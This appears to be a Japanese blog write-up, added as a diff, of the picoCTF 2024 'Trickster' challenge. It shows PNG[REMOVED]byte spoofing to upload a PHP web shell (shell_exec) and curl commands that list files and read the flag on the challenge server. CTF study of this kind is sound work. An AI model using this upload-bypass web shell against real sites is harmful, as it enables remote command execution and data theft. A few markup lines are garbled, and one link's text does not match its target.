@@ -1,0 +1,265 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <meta name="description" content="WriteUp: picoCTF 2024 - Trickster" />
+  <meta name="keywords" content="picoCTF, writeup, Trickster, 2024, CTF, セキュリティ">
+  <meta n人のe="author" content="ROY OZAKI">
+  <title>WriteUp: picoCTF 2024 - Trickster</title>
+  <!-- OGP (Open Graph Protocol) for X/Twitter etc -->
+  <meta property="og:title" content="WriteUp: picoCTF 2024 - Trickster" />
+  <meta property="og:description" content="Medium, Web Exploitation, PNG" />
+  <meta property="og:image" content="https://tech.royozaki.net/tech/jp/picoctf_trickster_top.png" />
+  <meta property="og:url" content="https://tech.royozaki.net/tech/jp/writeup_picoctf_Trickster.html" />
+  <meta property="og:type" content="article" />
+  <meta name="twitter:card" content="summary_large_image" />
+  <!-- Google's supporting meta tags below -->
+  <meta name="description" content="WriteUp: picoCTF 2024 - Trickster" />
+  <meta name="robots" content="max-snippet:-1, max-image-preview:large, max-video-preview:-1" />
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <!-- Google Adsense -->
+  <script async src="https://pagead2.googlesyndication.com/pagead/js/adsbygoogle.js?client=ca-pub-6593327951155350" crossorigin="anonymous"></script>
+  <!-- Google tag (gtag.js) -->
+  <script async src="https://www.googletagmanager.com/gtag/js?id=G-TKS9L511D0"></script>
+  <script>
+        window.dataLayer = window.dataLayer || [];
+            function gtag(){dataLayer.push(arguments);}
+        gtag('js', new Date());
+
+        gtag('confiTKS9L511D0');
+  </script>
+  <style>
+    body {
+      font-family: 'Consolas', 'Segoe UI', monospace;
+      background-color: #0f111a;
+      color: #e0e0e0;
+      margin: 0;
+      padding: 0;
+    }
+
+    header {
+      margin-bottom: 2rem;
+    }
+
+    .header-image {
+      width: 100%;
+     max-width: 1200px;
+      height: auto;
+      max-height: 400px;
+      display: block;
+      margin: 0 auto;
+      object-fit: contain;
+    }
+
+    main {
+      max-width: 880px;
+      margin: 0 auto;
+      padding: 2rem;
+      background-color: #1a1c29;
+      border-left: 6px solid #ff9900;
+      box-shadow: 0 0 20px rgba(255, 153, 0, 0.2);
+    }
+
+    h1, h2 {
+      color: #ff9900;
+    }
+
+    h1 {
+      font-size: 1.8em;
+      margin-top: 0;
+    }
+
+    h2 {
+      margin-top: 2rem;
+      font-size: 1.4em;
+      border-bottom: 1px dashed #ff9900;
+      padding-bottom: 0.2em;
+    }
+
+    p, ul {
+      font-size: 1em;
+      line-height: 1.8;
+    }
+
+    ul {
+      padding-left: 1.5em;
+    }
+
+    table {
+      width: 100%;
+      border-collapse: collapse;
+      margin-top: 1rem;
+      background-color: #13141f;
+    }
+
+    th, td {
+      border: 1px solid #ff9900;
+      padding: 0.75em;
+    }
+
+    th {
+      background-color: #ff9900;
+      color: #000;
+    }
+
+    code, pre {
+      background: #111318;
+      color: #ff9900;
+      padding: 1em;
+      border-radius: 5px;
+      display: block;
+      overflow-x: auto;
+      font-size: 0.95em;
+      margin-top: 1em;
+    }
+
+    .note {
+      background-color: #20252e;
+      border-left: 5px solid #ffeb3b;
+      padding: 1em;
+      margin: 1.5em 0;
+      color: #fff9c4;
+    }
+  </style>
+</head>
+<body>
+  <header>
+    <img src="./picoctf_trickster_top.png" alt="WriteUp: picoCTF 2024 - Trickster" class="header-image" />
+  </header>
+  <main>
+    <h1>WriteUp: picoCTF 2024 - Trickster</h1>
+
+    <h2>はじめに</h2>
+    <p>こんにちは。CTF初心者のロイといいます。<br>
+    今回はpicoCTFのTrickster（Medium, Web Exploitation）を解いたので、WriteUpを残しておきます。<br>
+    解法だけでなく、なるべく思考の過程を残したいと思っていますので、ご参考になれば幸いです。</p>
+
+    <h2>問題概要</h2>
+    <p>Descriptionによると「画像を処理するWebアプリをみつけた！PNGだけだけどね！」といった感じです。</p>
+    <p>challenge instanceを起動すると、リンクが表示されます。<br>
+      リンクをブラウザで開いてみると、こんな感じです。</p>
+    <img src="./picoctf_trickster.png" alt="picoCTF Trickster" class="header-image" />
+    <p>htmlをみても、ほんとファイルをアップロードする機能だけですね。</p>
+
+    <h2>とりあえずアップロードを試すか</h2>
+    <p>一旦ファイルなしで、Upload Fileボタンを押してみました。</p>
+    <img src="./picoctf_trickster_upload_nofile.png" alt="picoCTF Trickster upload nofile" class="header-image" />
+    <p>「ファイル名に'.png'が含まれてない」とのこと、ほんとPNGオンリーなんですね。</p>
+    <p>次に、適当なPNGファイルをアップロードしてみました。</p>
+    <img src="./picoctf_trickster_upload_file.png" alt="picoCTF Trickster upload file" class="header-image" />
+    <p>有効なPNGファイルとのことでアップロードできました。</p>
+
+    <h2>Webアプリは何を見てPNGファイルだと判断しているのか？</h2>
+    <p>先ほど画面に出たメッセージだと、ファイル名に'.png'を含んでいればアップロードできると。<br>
+      では、中身がテキストなのに、拡張子だけ.pngにしてもアップロードできるのか？</p>
+    <p>試しに、適当なテキストファイルを拡張子だけ.pngにしてアップロードしてみました。</p>
+    <img src="./picoctf_trickster_upload_textfile.png" alt="picoCTF Trickster upload textfile" class="header-image" />
+    <p>なんと、有効なPNGじゃないと。ちゃんと判断してるな。</p>
+    <p>ん？74657374ってなんだ？</p>
+    <p>74657374は、16進数でASCIIに直すと「test」か。</p>
+    <p>先ほどアップロードしたテキストファイルの中身じゃないか！？</p>
+    <p>ということは、アップロードしたファイルの中身を見てPNGかどうか判断しているのか。</p>
+    <p>ちょっとここでPNGファイルの中身について勉強すると、PNGファイルにはファイルの先頭に8バイトの<pre>89 50 4E 47 0D 0A 1A 0A</pre>が存在しているらしい。</p>
+    <p>ASCII文字にすると<pre>\x89PNG\r\n\x1a\n</pre>になる。<br>
+    PNGって入っているんですねぇ～、勉強になる。</p>
+
+    <h2>あれ？でも、どこにアップロードされてんのよ？</h2>
+    <p>ここまでの調査で、ファイル名に'.png'を入れて、ファイル中身の先頭にPNGファイル特有の文字列を入れてやれば、多分どんなファイルもアップロードできそうなことがわかりました。</p>
+    <p>そして、アップしたファイルを実行してflag取れそうじゃないか？という思考までは来れました。</p>
+    <p>でも、アップしたファイルってどこにあるのよ？あと、サーバー側の処理は何で動いているの？</p>
+    <p>それを調べないと。。。</p>
+    <p>アップ先については、tmp、uploads、file、imagesとか適当に入れてみるか。</p>
+    <p>結果、/uploads/にファイルがアップロードされていることがわかりました。</p>
+    <p>また、ブラウザの開発者ツールでレスポンスヘッダを確認したところ、X-Powered-By: PHP/8.0.30 となっており、PHPが動いていることがわかりました。</p>
+
+
+    <h2>では、実行可能ファイルをアップロードしていく！</h2>
+    <p>手順としては、ファイル名に'.png'を含んで、ファイル先頭にPNGファイル文字列を入れて、PHPで何かコマンドを実行させてみる。</p>
+    <p>まずは適当なPNGファイルをviで開いてみる。</p>
+    <img src="./picoctf_trickster_png_head.png" alt="picoCTF Trickster png head" class="header-image" />
+    <p>で、ファイル先頭行だけ残して、後ろにPHPのコマンドを入れます。<br>
+      こんな感じ</p>
+    <img src="./picoctf_trickster_png_php.png" alt="picoCTF Trickster png php" class="header-image" />
+    <p>保存したら、ファイル名を .png.php 拡張子に変更して、アップロードします。</p>
+    <pre><code>
+      $ curl -X POST http://atlas.picoctf.net:56965/ -F "file=@red.png.php" -o /dev/null -w '%{http_code}\n' -s
+      200
+    </code></pre>
+    <p>200が返って、無事アップロードできましたね。</p>
+    <p>次に、アップロードしたファイルを実行してみます。</p>
+    <pre><code>
+      $ curl -S http://atlas.picoctf.net:56965/uploads/red.png.php
+      �PNG
+      /var/www/html/uploads
+    </code></pre>
+    <p>無事、pwdコマンド実行されたようですね！</p>
+
+    <h2>flagをまさぐる～</h2>
+    <p>uploadsディレクトリにはアップロードしたファイルしかないみたいなので、更にその上をlsしてみます。</p>
+    <pre>
+      <code>
+      $ cat red.png.php
+      �PNG
+      &lt;?php
+      echo shell_exec('ls -la /var/www/html');
+      ?&gt;
+
+      $ curl -X POST http://atlas.picoctf.net:56965/ -F "file=@red.png.php" -o /dev/null -w '%{http_code}\n' -s
+      200
+
+      $ curl -S http://atlas.picoctf.net:56965/uploads/red.png.php
+      �PNG
+      total 16
+      drwxrwxrwt 1 www-data www-data   21 Mar 11  2024 .
+      drwxr-xr-x 1 root     root       18 Nov 21  2023 ..
+      -rw-r--r-- 1 root     root       49 Mar 11  2024 MFRDAZLDMUYDG.txt
+      -rw-r--r-- 1 root     root     1572 Feb  7  2024 index.php
+      -rw-r--r-- 1 root     root      415 Feb  7  2024 instructions.txt
+      -rw-r--r-- 1 root     root       62 Feb  7  2024 robots.txt
+      drwxr-xr-x 1 www-data root       40 May 15 08:37 uploads
+    </code></pre>
+    <p>なんだか MFRDAZLDMUYDG.txt って怪しいですよね。</p>
+    <p>中身を見てみましょう。</p>
+    <pre><code>
+      $ cat red.png.php
+      �PNG
+      &lt;?php
+      echo shell_exec('cat /var/www/html/MFRDAZLDMUYDG.txt');
+      ?&gt;
+
+      $ curl -X POST http://atlas.picoctf.net:59759/ -F "file=@red.png.php" -o /dev/null -w '%{http_code}\n' -s
+      200
+
+      $ curl -S http://atlas.picoctf.net:59759/uploads/red.png.php
+      �PNG
+      /* picoCTF{ここはマスクしておきますね} */
+      </code></pre>
+    <p>無事flagをゲットしました！</p>
+
+    <h2>おまけ</h2>
+    <p>ドキュメントルートディレクトリに instructions.txt というファイルもありまして、それも見てみると</p>
+    <pre><code>
+      $ curl -S http://atlas.picoctf.net:59759/uploads/red.png.php
+      �PNG
+      Let's create a web app for PNG Images processing.
+      It needs to:
+      Allow users to upload PNG images
+        look for ".png" extension in the submitted files
+        make sure the magic bytes match (not sure what this is exactly but wikipedia says that the first few bytes contain 'PNG' in hexadecimal: "50 4E 47" )
+      after validation, store the uploaded files so that the admin can retrieve them later and do the necessary processing.
+    </code></pre>
+    <p>PNGの先頭バイトはマジックバイトって言うみたいですね。</p>
+
+
+    <h2>参考資料</h2>
+    <p>PNGファイルについて：<a href="https://qiita.com/kouheiszk/items/17485ccb902e8190923b" target="_blank" rel="noopener noreferrer">https://qiita.com/juno_rmks/items/a707228a0682f529298d</a></p>
+  </main>
+  <div>
+    <div class="site-title"><a href="https://tech.royozaki.net/tech/jp/" rel="home">TECH BLOG BY OZAKI</a></div>
+  </div>
+  <footer>
+    <p>&copy; 2025 ROY OZAKI. All rights reserved.</p>
+  </footer>
+</body>
+</html>
